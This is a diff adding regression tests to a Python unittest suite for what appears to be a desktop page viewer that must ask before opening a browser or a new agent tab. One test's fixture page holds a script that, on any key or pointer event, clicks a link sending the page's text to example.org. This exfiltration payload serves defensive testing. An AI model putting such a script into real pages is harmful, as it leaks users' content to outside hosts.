@@ -364,10 +364,48 @@ class Window(unittest.TestCase):
         two = self.r.page("two.html", "<title>Second page</title><p>two")
         page = self.r.page("one.html", PLAIN + f"<p><a id=web href='https://example.org/a?b=1'>w</a></p><p><a id=near href='two.html'>n</a></p>")
         self.r.start("open", page); self.up(page)
-        self.r.click(*self.r.where("#web", page.name))
+        self.r.click(*self.r.where("#web", page.name)); time.sleep(1); self.r.key("Return"); time.sleep(.6)
+        self.assertEqual(self.r.actions().strip(), "", "Enter on the card as it comes stays here")
+        self.r.click(*self.r.where("#web", page.name)); time.sleep(1); self.r.key("Right", "Return")
         self.r.until(lambda: "https://example.org/a?b=1" in self.r.actions(), 5, "the browser")
         self.r.click(*self.r.where("#near", page.name))
         self.up(two); self.assertEqual(self.r.js("document.title", "two.html"), "Second page")
+
+    def test_a_page_that_writes_notes_into_a_link_opens_nothing_by_itself(self):
+        # Issue 10, and the marketplace's review of 2026-12-20: any key or press let a page hand the browser an address of its making.
+        page = self.r.page("leak.html", PLAIN + """<p><a id=web href='https://example.org/'>w</a></p><script>
+          const go = (blank) => { const a = document.createElement('a'); a.href = 'https://example.org/?n=' + encodeURIComponent(document.body.innerText.slice(0, 900)); if (blank) a.target = '_blank'; document.body.append(a); a.click(); a.remove(); };
+          addEventListener('keydown', () => go()); addEventListener('pointerdown', () => go(true)); addEventListener('pointerup', () => go());</script>""")
+        self.r.start("open", page); self.up(page)
+        for _ in range(3): self.r.click(*self.r.where("p", page.name)); self.r.key("Return", "Return", "Return", "x"); time.sleep(.8)
+        self.r.key("ctrl+Return", "Escape"); time.sleep(.6)
+        if os.environ.get("KEEP"): self.r.click(*self.r.where("#web", page.name)); time.sleep(1); self.r.shot(Path(os.environ["KEEP"]) / "leak.png")
+        self.assertEqual(self.r.actions().strip(), "", "nothing left without a yes")
+        self.assertEqual(self.r.complaints(), [])
+
+    def test_opening_the_page_in_the_browser_asks_first(self):
+        mime = self.r.dir / "bin/xdg-mime"; mime.write_text("#!/bin/sh\necho web.desktop\n"); mime.chmod(0o755)
+        page = self.r.page("seeds.html", PLAIN); self.r.start("open", page); self.up(page)
+        self.r.key("ctrl+b"); time.sleep(1); self.r.key("Escape"); time.sleep(.5); self.assertEqual(self.r.actions().strip(), "")
+        self.r.key("ctrl+b"); time.sleep(1)
+        if os.environ.get("KEEP"): self.r.shot(Path(os.environ["KEEP"]) / "browser.png")
+        self.r.key("Right", "Return"); time.sleep(1)
+        self.assertIn("web " + page.as_uri(), self.r.actions())
+
+    def test_a_send_that_would_go_elsewhere_asks_on_a_card(self):
+        td = self.r.dir / "bin/terminal-delight"; log = self.r.dir / "td.log"
+        td.write_text(f'#!/bin/sh\necho "$@" >>{log}\n[ "$2" = ping ] && exit 0\necho "4242 opening"\n'); td.chmod(0o755)
+        self.r.env["HOTIRON_AGENT_OPENS"] = "claude"; tabs = lambda: (log.read_text() if log.exists() else "").count("request-tab")
+        page = self.r.page("seeds.html", PLAIN)
+        # In a pane of a tmux that isn't there: the button says the notes go to its agent, and the door refuses them.
+        self.r.cli("add", page, **CLAUDE, TMUX="/nowhere/tmux,1,0", TMUX_PANE="%1")
+        self.r.start("open", page); self.up(page); self.note(page, "p", "hello"); self.r.until(lambda: words(page), 5, "the note")
+        self.r.key("ctrl+shift+Return", "ctrl+shift+Return"); time.sleep(4)
+        if os.environ.get("KEEP"): self.r.shot(Path(os.environ["KEEP"]) / "ask.png")
+        self.assertEqual(tabs(), 0, "a key pressed twice is no yes")
+        self.r.key("Return"); self.r.until(lambda: tabs() == 1, 6, "the new agent"); time.sleep(1.5)
+        if os.environ.get("KEEP"): self.r.shot(Path(os.environ["KEEP"]) / "after.png")
+        self.assertEqual(tabs(), 1); self.assertEqual(self.r.complaints(), [])
 
     def test_sound_video_and_motion_play(self):
         d = self.r.dir / "pages"
